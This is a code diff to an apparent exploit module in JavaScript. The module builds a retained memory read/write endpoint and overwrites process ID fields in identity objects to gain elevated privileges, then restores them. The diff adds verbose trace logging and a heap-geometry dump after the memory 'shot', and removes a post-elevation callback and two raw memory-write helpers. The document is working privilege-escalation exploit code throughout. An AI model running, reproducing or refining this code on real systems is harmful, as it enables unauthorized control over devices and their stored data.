@@ -1,5 +1,7 @@
 import coreRuntime from "../runtime.mjs";
 import {isSafeCacheTailOrCleanEntries} from "../helpers/util.mjs";
+import {collectPrePromotionGeometry, formatPrePromotionGeometryLines} from "../helpers/fs-wave-geometry.mjs";
+import {isVerboseLogging, log, verboseLog} from "../logger.mjs";
 
 const {
     AnalysisBytes,
@@ -47,9 +49,10 @@ export async function runPromotionStep(input) {
                                   verifiedIdentityTargets, domainSession, candidateHandle, addressPlan)) {
         promotionOutcome = await runPromotionAndUserStorageProbe({
             config, addressPlan, addressCopy, domainSession, candidateHandle,
+            geometryFeatures: input.geometryFeatures,
             helpers, verifiedIdentityTargets,
+            readCounters: input.readCounters,
             savedHandle: input.savedHandle,
-            onElevated: input.onElevated,
             readFsAddressBytes: helpers.readFsAddressBytes
         });
         addressCopy = promotionOutcome.addressCopy || addressCopy;
@@ -71,7 +74,6 @@ export async function runPromotionStep(input) {
     return {promotionAttempted, promotionOutcome, promotionRestored,
         promotionRetained: !!promotionOutcome?.promotionRetained,
         addressCopy, workerStateSafe,
-        downstreamCompleted: !!promotionOutcome?.downstreamCompleted,
         retireRetainedEndpoint: promotionOutcome &&
           promotionOutcome.retireRetainedEndpoint};
 }
@@ -88,6 +90,8 @@ export async function runPromotionStep(input) {
 export async function runPromotionAndUserStorageProbe(input) {
     const {config, addressPlan, domainSession, candidateHandle, helpers,
         verifiedIdentityTargets, readFsAddressBytes} = input;
+    const geometryFeatures = input.geometryFeatures || null;
+    const readCounters = typeof input.readCounters === "function" ? input.readCounters : null;
     const CONTROL_SIZE = config.CONTROL_SIZE;
     let addressCopy = input.addressCopy;
     let activePlan = addressPlan;
@@ -96,10 +100,13 @@ export async function runPromotionAndUserStorageProbe(input) {
     let retainedEndpointReady = false;
     const outcome = {promoted: false, openedUserFs: false,
         listedUserRoot: false, restored: false, listCount: 0,
-        downstreamStarted: false, downstreamCompleted: false,
         promotionRetained: false, contentFsHandleClosed: true,
         contentFsDomainObjectClosed: true};
     const fields = verifiedIdentityTargets.fields;
+
+    if (isVerboseLogging()) {
+        await verboseLog("PROMOTION TRACE: transaction enter · fields=" + fields.length);
+    }
 
     /*
      * readFsAddressBytes can prepend bytes from the start of its 0x28000-byte cache
@@ -444,45 +451,6 @@ export async function runPromotionAndUserStorageProbe(input) {
         }
     }
 
-    async function retainedWriteMemoryUnverified(address, bytes, stageName) {
-        const state = retainedEndpoint;
-
-        if (isInvalidUnverifiedRetainedWriteRange(state, address, bytes)) {
-            throw new Error(stageName + " invalid unverified retained-memory write");
-        }
-
-        await setRetainedPointer(address);
-        await logicalWrite(state.dataOffset, bytes, stageName);
-    }
-
-    async function compareWriteFsMemory(address, expectedBefore,
-                                        expectedAfter, stageName) {
-        if (!outcome.promoted || !retainedEndpointReady) {
-            throw new Error(stageName + " requires the verified elevated endpoint");
-        }
-
-        if (hasInvalidWriteSnapshots(address, expectedBefore, expectedAfter)) {
-            throw new Error(stageName + " requires equal, bounded byte snapshots");
-        }
-
-        const before = await retainedReadMemory(address, expectedBefore.length,
-                                                stageName + " precondition");
-
-        if (!AnalysisBytes.equal(before, expectedBefore)) {
-            throw new Error(stageName + " precondition differs; no write issued");
-        }
-
-        await retainedWriteMemory(address, expectedAfter, stageName);
-        const after = await retainedReadMemory(address, expectedAfter.length,
-                                               stageName + " readback");
-
-        if (!AnalysisBytes.equal(after, expectedAfter)) {
-            throw new Error(stageName + " exact readback differs");
-        }
-
-        return {address, length: expectedAfter.length, verified: true};
-    }
-
     async function installRetainedEndpoint(layout) {
         if (isInvalidRetainedEndpointLayout(layout)) {
             const counts = verifiedIdentityTargets?.retainedCounts;
@@ -506,7 +474,22 @@ export async function runPromotionAndUserStorageProbe(input) {
 
         const arrayPlan = buildTargetPlan(array, "retained cache array");
         retainedSetupStarted = true;
+
+        if (isVerboseLogging()) {
+            await verboseLog("PROMOTION TRACE: retained-array plan ready · array=0x" +
+                array.toString(16) + " target=0x" + Number(arrayPlan.target).toString(16) +
+                " bias=0x" + Number(arrayPlan.addressBias).toString(16) +
+                " readOffset=0x" + Number(arrayPlan.readOffset).toString(16) +
+                " cycle=0x" + Number(arrayPlan.cycle || config.ROOT_CAPTURE_CHUNK).toString(16) +
+                " bytes=" + arrayPlan.bytes.length);
+        }
+
         await installPlan(arrayPlan, "cache-retained-array");
+
+        if (isVerboseLogging()) {
+            await verboseLog("PROMOTION TRACE: retained-array wave installed");
+        }
+
         const before = await readMappedMemory(array, 0x5A0,
                                               "retained cache array snapshot", arrayPlan);
 
@@ -679,7 +662,6 @@ export async function runPromotionAndUserStorageProbe(input) {
      */
     let contentFsHandle = 0;
     let contentFsObjectIds = [];
-    let downstreamSafeToRestore = true;
     let promotedSessionRetained = false;
 
     try {
@@ -705,7 +687,16 @@ export async function runPromotionAndUserStorageProbe(input) {
                         previous.name + " identity object");
                 }
             }
+
+            if (isVerboseLogging()) {
+                await verboseLog("PROMOTION TRACE: pre-write " + field.name + " read start");
+            }
+
             const current = await readObject(field, "pre-write");
+
+            if (isVerboseLogging()) {
+                await verboseLog("PROMOTION TRACE: pre-write " + field.name + " read done");
+            }
 
             if (!AnalysisBytes.equal(current, field.beforeBytes)) {
                 throw new Error(field.name + " object changed since the original verification");
@@ -716,8 +707,17 @@ export async function runPromotionAndUserStorageProbe(input) {
                                      field.pidOffset, 1n);
         }
 
+        if (isVerboseLogging()) {
+            await verboseLog("PROMOTION TRACE: identity snapshots verified");
+        }
+
         // ----- Phase 2: Install the retained memory endpoint -----
         await installRetainedEndpoint(verifiedIdentityTargets.retainedCache);
+
+        if (isVerboseLogging()) {
+            await verboseLog("PROMOTION TRACE: retained endpoint installed");
+        }
+
         for (let ei = 0; ei < fields.length; ei++) {
             const endpointField = fields[ei];
             const endpointRead = await readObject(endpointField,
@@ -727,6 +727,22 @@ export async function runPromotionAndUserStorageProbe(input) {
                                      endpointField.beforeBytes)) {
                 throw new Error(endpointField.name + " object changed during retained endpoint installation");
             }
+        }
+
+        /*
+         * Verbose only: dump the class allocator geometry through the retained endpoint, before
+         * the PID write. The snapshot is read-only (counters untouched) and never throws: a
+         * refused read leaves the promotion where it was. It is the only place that sees the
+         * heap the shot left behind, because a miss never installs this endpoint.
+         */
+        if (isVerboseLogging()) {
+            await logGeometrySnapshot({
+                read: retainedReadMemory,
+                rootVptr: verifiedIdentityTargets.domainLayout?.rootVptr,
+                arrayAddress: verifiedIdentityTargets.retainedCache?.array,
+                features: geometryFeatures,
+                readCounters
+            });
         }
 
         // ----- Phase 3: Write the promoted PID values -----
@@ -874,38 +890,6 @@ export async function runPromotionAndUserStorageProbe(input) {
         promotedSessionRetained = true;
         outcome.promotionRetained = true;
 
-        // ----- Phase 6: Run dependent stages while elevated -----
-        if (typeof input.onElevated === "function") {
-            outcome.downstreamStarted = true;
-            downstreamSafeToRestore = false;
-            outcome.downstream = await input.onElevated({
-                domainSession,
-                savedHandle: input.savedHandle || addressCopy.savedHandle,
-                candidateHandle,
-                addressPlan,
-                domainLayout: verifiedIdentityTargets.domainLayout,
-                readFsMemory: (address, length, stageName) =>
-                    retainedReadMemory(address, length,
-                                       stageName || "dependent FS read"),
-                writeFsMemoryUnverified: (address, bytes, stageName) =>
-                    retainedWriteMemoryUnverified(address, bytes,
-                                                  stageName || "dependent FS one-shot write"),
-                compareWriteFsMemory,
-                identityObjects: fields.map(function(field) {
-                    return {name: field.name, object: field.object,
-                        objectSize: field.objectSize, pidOffset: field.pidOffset,
-                        pid: field.before,
-                        originalBytes: field.beforeBytes.slice(),
-                        promotedBytes: field.expectedPromotedBytes.slice()};
-                })
-            });
-            outcome.downstreamCompleted = !!outcome.downstream?.completed;
-            downstreamSafeToRestore = !!outcome.downstream?.safeToRestore;
-
-            if (!outcome.downstreamCompleted || !downstreamSafeToRestore) {
-                throw new Error("dependent stages did not prove a safe handoff for PID restoration");
-            }
-        }
     } catch (error) {
         outcome.error = error.message;
     } finally {
@@ -960,12 +944,7 @@ export async function runPromotionAndUserStorageProbe(input) {
             let restoreOk = true;
             const restoreFailureDetails = [];
 
-            if (retainedEndpointReady && !downstreamSafeToRestore) {
-                restoreOk = false;
-                restoreFailureDetails.push("dependent-stages-left-live-state-unverified");
-                addressCopy = {...addressCopy, workerStateSafe: false,
-                    retainedEndpointUnsafe: true};
-            } else if (retainedEndpointReady) {
+            if (retainedEndpointReady) {
                 const restoreStates = new Array(fields.length);
                 for (let ci = 0; ci < fields.length; ci++) {
                     const checkField = fields[ci];
@@ -1124,6 +1103,26 @@ export async function runPromotionAndUserStorageProbe(input) {
     return outcome;
 }
 
+/** Emit the FS-GEO block through the retained endpoint; verbose callers only, never throws. */
+async function logGeometrySnapshot({read, rootVptr, arrayAddress, features, readCounters}) {
+    let lines;
+
+    try {
+        const snapshot = await collectPrePromotionGeometry({
+            read, rootVptr, arrayAddress, features, readCounters
+        });
+
+        lines = formatPrePromotionGeometryLines(snapshot, "pre-promotion");
+    } catch (error) {
+        await log("FS-GEO: snapshot failed · " + String(error?.message || error));
+        return;
+    }
+
+    for (let index = 0; index < lines.length; index++) {
+        await log(lines[index]);
+    }
+}
+
 function closeDomainObject(sessionHandle, objectId) {
     if (!sessionHandle || !objectId) {
         return 0xFFFFFFFF;
@@ -1186,19 +1185,6 @@ function isInvalidRetainedWriteRange(state, address, bytes) {
     return !state || !state.canonical || !Number.isSafeInteger(address) ||
         !bytes || bytes.length <= 0 || bytes.length > 0x600000 ||
         address < 0x100000000 || address + bytes.length >= 0x8000000000;
-}
-
-function isInvalidUnverifiedRetainedWriteRange(state, address, bytes) {
-    return !state || !state.canonical || !Number.isSafeInteger(address) ||
-        !bytes || bytes.length <= 0 || bytes.length > 0x100 ||
-        address < 0x100000000 || address + bytes.length >= 0x8000000000;
-}
-
-function hasInvalidWriteSnapshots(address, expectedBefore, expectedAfter) {
-    return !Number.isSafeInteger(address) || !Array.isArray(expectedBefore) ||
-        !Array.isArray(expectedAfter) || expectedBefore.length === 0 ||
-        expectedBefore.length !== expectedAfter.length ||
-        expectedBefore.length > 0x100;
 }
 
 function isInvalidRetainedEndpointLayout(layout) {
